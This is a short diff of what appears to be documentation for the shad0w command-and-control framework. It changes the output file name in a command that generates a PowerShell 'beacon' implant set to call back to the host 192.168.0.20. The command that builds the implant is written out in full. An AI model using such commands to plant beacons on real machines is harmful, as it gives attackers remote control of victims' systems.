@@ -210,7 +210,7 @@ This is just to test the payload and not for use in the real world.
 Generate a secure static beacon in PowerShell format. Size: 3263906 bytes
 
 ```
-shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f psh -o update.psh
+shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f psh -o update.ps1
 ```
 
 Generate a secure static beacon in ShellCode format. Size: 661664 bytes
